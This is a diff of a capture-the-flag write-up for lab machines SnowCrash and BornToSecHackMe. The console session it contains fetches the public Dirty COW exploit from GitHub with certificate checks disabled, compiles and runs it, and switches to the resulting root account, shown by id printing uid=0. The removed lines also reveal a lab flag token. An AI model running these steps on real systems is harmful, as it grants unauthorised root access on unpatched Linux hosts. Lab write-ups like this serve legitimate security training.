@@ -1,18 +1,16 @@
 # Abstract
 
 ```console
-level14@SnowCrash:~$ cd /tmp
-level14@SnowCrash:/tmp$ wget --no-check-certificate https://raw.githubusercontent.com/firefart/dirtycow/master/dirty.c
+laurie@BornToSecHackMe:~$ wget --no-check-certificate https://raw.githubusercontent.com/firefart/dirtycow/master/dirty.c
 [...]
-level14@SnowCrash:/tmp$ gcc -pthread dirty.c -o dirty -lcrypt
-level14@SnowCrash:/tmp$ ./dirty password
+laurie@BornToSecHackMe:~$ gcc -pthread dirty.c -o dirty -lcrypt
+laurie@BornToSecHackMe:~$ ./dirty password
 [...]
-level14@SnowCrash:/tmp$ su firefart
+laurie@BornToSecHackMe:~$ su firefart
 Password:
-firefart@SnowCrash:~# su flag14
-Congratulation. Type getflag to get the key and send it to me the owner of this livecd :)
-flag14@SnowCrash:~$ getflag
-Check flag.Here is your token : 7QiHafiNa3HVozsaXkawuYrTstxbpABHD8CPnHJ
+firefart@BornToSecHackMe:/home/laurie# id
+uid=0(firefart) gid=0(root) groups=0(root)
+firefart@BornToSecHackMe:/home/laurie#
 ```
 
 ***
